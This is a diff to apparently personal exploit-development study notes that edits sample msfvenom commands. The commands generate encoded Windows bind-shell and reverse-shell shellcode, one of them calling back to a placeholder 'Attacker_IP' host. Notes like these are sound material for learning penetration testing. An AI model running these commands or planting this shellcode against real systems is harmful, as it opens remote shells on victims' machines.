@@ -92,10 +92,10 @@ Use msfvenom to generate shellcode
 * Can use Encoder: x86/alpha_upper to avoid invalid characters in shell code (bigger size payload, btw)
 
 Sample msfvenom
-* In Perl: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f perl EXITFUNC=seh LPORT=4444 `
-* In C: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f c EXITFUNC=seh LPORT=4444 `
-* Use Exit Thread to avoid program crash `root@kali:~# msfvenom -p windows/shell_reverse_tcp LHOST=10.0.0.4 LPORT=443
-EXITFUNC=thread -f c –e x86/shikata_ga_nai -b "\x00\x0a\x0d"`
+* In Perl: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f perl `
+* In C: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f c `
+* In Python: `msfvenom -p windows/shell_reverse_tcp –e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=thread LHOST=Attacker_IP LPORT=4444  -f python`
+* Use Exit Thread to avoid program crash.
 * -p –payload name
 * -e –encode format
 * -b –bad characters to omit <======= (In this case “\x00” and “\x0a”)
